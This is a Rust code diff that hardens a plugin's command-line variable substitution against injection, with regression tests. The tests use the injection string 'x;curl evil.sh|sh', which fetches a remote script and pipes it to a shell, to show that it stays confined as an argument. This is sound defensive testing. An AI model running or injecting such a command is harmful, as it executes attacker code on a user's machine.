@@ -265,16 +265,42 @@ impl Plugin {
         })
     }
 
-    /// The command line with variables filled in.
+    /// The command line with variables filled in, in one pass: a value is
+    /// never read again for variables. Only names that start with a letter
+    /// or `_` are variables, so a caller's `1` or empty name (the web page
+    /// and MCP send any names) cannot replace a script's `$1` or every `$`.
     pub fn command_line(&self, vars: &[(&str, &str)]) -> Vec<String> {
+        let mut vars: Vec<(&str, &str)> = vars.iter().copied().filter(|(k, _)| var_name(k)).collect();
+        // Longest names first, so $NAMESPACE is not read as $NAME + "SPACE".
+        vars.sort_by_key(|(k, _)| std::cmp::Reverse(k.len()));
         let fill = |s: &str| {
-            // Longest names first, so $NAMESPACE is not read as $NAME + "SPACE".
-            let mut vars = vars.to_vec();
-            vars.sort_by_key(|(k, _)| std::cmp::Reverse(k.len()));
-            vars.iter().fold(s.to_string(), |acc, (k, v)| acc.replace(&format!("${k}"), v))
+            let mut out = String::with_capacity(s.len());
+            let mut rest = s;
+            while let Some(at) = rest.find('$') {
+                out.push_str(&rest[..at]);
+                let after = &rest[at + 1..];
+                match vars.iter().find(|(k, _)| after.starts_with(k)) {
+                    Some((k, v)) => {
+                        out.push_str(v);
+                        rest = &after[k.len()..];
+                    }
+                    None => {
+                        out.push('$');
+                        rest = after;
+                    }
+                }
+            }
+            out.push_str(rest);
+            out
         };
         std::iter::once(self.command.clone()).chain(self.args.iter().map(|a| fill(a))).collect()
     }
+}
+
+/// A plugin variable's name: a letter or `_`, then letters, digits or `_`.
+fn var_name(k: &str) -> bool {
+    k.chars().next().is_some_and(|c| c.is_ascii_alphabetic() || c == '_')
+        && k.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
 }
 
 /// A terminal color as CSS: the xterm palette for named and indexed colors.
@@ -719,6 +745,12 @@ mod tests {
         let evil = "x;curl evil.sh|sh";
         let cmd = p.command_line(&[("NAME", evil), ("NAMESPACE", "default")]);
         assert_eq!(cmd, ["sh", "-c", r#"kubectl logs "$1" -n "$2""#, "sh", evil, "default"]);
+        // Names a caller makes up cannot reach the script: not `1`, not ``.
+        let cmd = p.command_line(&[("1", evil), ("", evil), ("NAME", "web"), ("NAMESPACE", "default")]);
+        assert_eq!(cmd, ["sh", "-c", r#"kubectl logs "$1" -n "$2""#, "sh", "web", "default"]);
+        // A value is not read again for variables.
+        let cmd = p.command_line(&[("NAME", "$NAMESPACE"), ("NAMESPACE", "default")]);
+        assert_eq!(cmd[4..], ["$NAMESPACE", "default"]);
     }
 
     #[test]
